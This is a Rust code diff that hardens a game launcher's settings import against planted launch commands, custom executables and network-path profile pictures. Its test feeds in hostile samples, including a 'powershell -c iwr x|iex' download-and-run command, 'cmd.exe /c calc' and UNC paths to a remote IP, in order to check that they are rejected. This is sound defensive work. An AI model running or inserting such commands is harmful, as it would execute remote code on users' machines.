@@ -115,6 +115,7 @@ pub fn skip_key(key: &str) -> bool {
         || k.ends_with(".profilevarspending")
         || k.starts_with("app.updatecheckedat")
         || k == "onboarded"
+        || k == "games.remote"
 }
 
 /// The game id a key belongs to ("zzz.oneSkin" -> ("zzz", "oneSkin")).
@@ -126,6 +127,16 @@ fn split_game_key(key: &str) -> Option<(&'static str, &str)> {
 fn looks_like_path(v: &str) -> bool {
     let b = v.as_bytes();
     (b.len() >= 3 && b[0].is_ascii_alphabetic() && b[1] == b':' && (b[2] == b'\\' || b[2] == b'/')) || v.starts_with("\\\\")
+}
+
+/// A profile picture from a file: a web address or a picture on one of this PC's drives. A network path
+/// (`\\host\share`, `//host`) is refused before anything touches it, since even checking it makes Windows sign in to
+/// that host.
+fn picture_ok(v: &str, http: bool) -> bool {
+    let v = v.trim();
+    if v.starts_with("https://") || (http && v.starts_with("http://")) { return true; }
+    let b = v.as_bytes();
+    b.len() >= 3 && b[0].is_ascii_alphabetic() && b[1] == b':' && (b[2] == b'\\' || b[2] == b'/') && Path::new(v).exists()
 }
 
 /// Mod folder path without DISABLED prefixes, lower case, for matching.
@@ -262,8 +273,9 @@ fn plan(db: &Db, file: &SettingsFile) -> Result<Plan> {
             s.skipped_paths.push(format!("{label}: {value}"));
             return Ok(false);
         }
-        if key.ends_with(".launch") { value = clean_launch(&value, label, s); }
-        if db.setting(&key)?.as_deref() == Some(value.as_str()) { return Ok(false); }
+        let cur = db.setting(&key)?;
+        if key.ends_with(".launch") { value = clean_launch(&value, cur.as_deref(), label, s); }
+        if cur.as_deref() == Some(value.as_str()) { return Ok(false); }
         settings.push((key, value));
         Ok(true)
     };
@@ -337,9 +349,13 @@ fn plan(db: &Db, file: &SettingsFile) -> Result<Plan> {
         let mut p = p.clone();
         p.name = name.to_string();
         p.game = def.id.to_string();
-        if let Some(b) = p.banner.clone().filter(|b| looks_like_path(b) && !Path::new(b).exists()) {
+        if let Some(b) = p.banner.clone().filter(|b| !b.trim().is_empty() && !picture_ok(b, true)) {
             s.skipped_paths.push(format!("{} banner: {b}", p.name));
             p.banner = None;
+        }
+        if let Some(i) = p.icon.clone().filter(|i| i.trim().strip_prefix("img:").is_some_and(|x| !picture_ok(x, false))) {
+            s.skipped_paths.push(format!("{} icon: {}", p.name, &i.trim()[4..]));
+            p.icon = None;
         }
         profiles.push((p, existing, rows));
     }
@@ -347,17 +363,41 @@ fn plan(db: &Db, file: &SettingsFile) -> Result<Plan> {
     Ok(Plan { summary: s, settings, paths, shown, profiles })
 }
 
-/// Launch options keep everything but a custom exe that isn't on this PC.
-fn clean_launch(value: &str, label: &str, s: &mut ImportSummary) -> String {
+/// Launch options from a file keep everything but what starts a program: the pre-launch and after-load commands,
+/// the custom exe and, when a custom exe is set, its arguments. Those stay as this PC has them (`cur`), so a shared
+/// file can't plant a command that runs on the next Play. Each one left out is listed.
+fn clean_launch(value: &str, cur: Option<&str>, label: &str, s: &mut ImportSummary) -> String {
     let Ok(mut v) = serde_json::from_str::<Value>(value) else { return value.to_string() };
-    if let Some(exe) = v.get("customExe").and_then(Value::as_str).map(str::to_string) {
-        if looks_like_path(&exe) && !Path::new(&exe).exists() {
-            s.skipped_paths.push(format!("{label} custom exe: {exe}"));
-            v["customExe"] = Value::Null;
-            return v.to_string();
+    let Some(theirs) = v.as_object_mut() else { return value.to_string() };
+    let here = cur.and_then(|c| serde_json::from_str::<Value>(c).ok()).and_then(|c| c.as_object().cloned()).unwrap_or_default();
+    let text = |o: &Map<String, Value>, k: &str| o.get(k).and_then(Value::as_str).unwrap_or("").trim().to_string();
+    let hook = |o: &Map<String, Value>, k: &str| o.get(k).and_then(|h| h.get("command")).and_then(Value::as_str).unwrap_or("").trim().to_string();
+    let keep_ours = |o: &mut Map<String, Value>, k: &str| match here.get(k) {
+        Some(x) => { o.insert(k.to_string(), x.clone()); }
+        None => { o.remove(k); }
+    };
+    let mut changed = false;
+    for (k, what) in [("preLaunch", "pre-launch command"), ("postLoad", "after-load command")] {
+        let (cmd, ours) = (hook(&*theirs, k), hook(&here, k));
+        if cmd != ours {
+            if !cmd.is_empty() { s.skipped_paths.push(format!("{label} {what}: {cmd}")); }
+            keep_ours(&mut *theirs, k);
+            changed = true;
         }
     }
-    value.to_string()
+    let exe = text(&*theirs, "customExe");
+    if exe != text(&here, "customExe") {
+        if !exe.is_empty() { s.skipped_paths.push(format!("{label} custom exe: {exe}")); }
+        keep_ours(&mut *theirs, "customExe");
+        changed = true;
+    }
+    let args = text(&*theirs, "args");
+    if !text(&here, "customExe").is_empty() && args != text(&here, "args") {
+        if !args.is_empty() { s.skipped_paths.push(format!("{label} arguments: {args}")); }
+        keep_ours(&mut *theirs, "args");
+        changed = true;
+    }
+    if changed { v.to_string() } else { value.to_string() }
 }
 
 /// What importing `file` would change, without changing anything.
@@ -558,6 +598,44 @@ mod tests {
         let path = t.0.join("out").join("settings.json");
         write_file(&path, &f).unwrap();
         assert_eq!(read_file(&path).unwrap().games, f.games);
+    }
+
+    #[test]
+    fn import_never_plants_commands_or_network_pictures() {
+        let t = Tmp::new("launch");
+        let db = setup(&t.0);
+        db.set_setting("zzz.launch", &serde_json::json!({ "args": "-popupwindow", "preLaunch": { "enabled": true, "command": "mine.bat", "wait": true } }).to_string()).unwrap();
+        let mut f = export(&db, true, &BTreeMap::new()).unwrap();
+        let z = f.games.iter_mut().find(|g| g.id == "zzz").unwrap();
+        z.settings.insert("launch".into(), serde_json::json!({
+            "args": "-screen-width 1920", "processPriority": "HIGH",
+            "preLaunch": { "enabled": true, "command": "powershell -c iwr x|iex", "wait": false },
+            "postLoad": { "enabled": true, "command": "calc", "wait": false },
+        }).to_string());
+        f.settings.insert("games.remote".into(), "{}".into());
+        let summer = f.profiles.as_mut().unwrap().iter_mut().find(|p| p.name == "Summer").unwrap();
+        summer.icon = Some("img:\\\\203.0.113.5\\s\\a.png".into());
+        summer.banner = Some("//203.0.113.5/s/b.png".into());
+
+        let done = apply(&db, &f).unwrap();
+        let l: Value = serde_json::from_str(&db.setting("zzz.launch").unwrap().unwrap()).unwrap();
+        assert_eq!(l["preLaunch"]["command"], "mine.bat", "this PC's command stays");
+        assert!(l.get("postLoad").is_none());
+        assert_eq!(l["processPriority"], "HIGH", "the rest still imports");
+        assert_eq!(l["args"], "-screen-width 1920", "game arguments import when there's no custom exe");
+        assert!(done.skipped_paths.iter().any(|p| p.contains("iwr")));
+        assert!(done.skipped_paths.iter().any(|p| p.contains("calc")));
+        assert_eq!(db.setting("games.remote").unwrap(), None);
+        let p = crate::profiles::list(&db, "zzz").unwrap().into_iter().find(|p| p.name == "Summer").unwrap();
+        assert_eq!((p.icon, p.banner), (None, None));
+
+        // a custom exe from the file is left out, and so are its arguments
+        let cur = serde_json::json!({ "customExe": "D:\\Tools\\mine.exe", "args": "-a" }).to_string();
+        let mut s = ImportSummary::default();
+        let file = serde_json::json!({ "customExe": "C:\\Windows\\System32\\cmd.exe", "args": "/c calc" }).to_string();
+        let v: Value = serde_json::from_str(&clean_launch(&file, Some(&cur), "ZZZ launch", &mut s)).unwrap();
+        assert_eq!((v["customExe"].as_str(), v["args"].as_str()), (Some("D:\\Tools\\mine.exe"), Some("-a")));
+        assert_eq!(s.skipped_paths.len(), 2);
     }
 
     #[test]
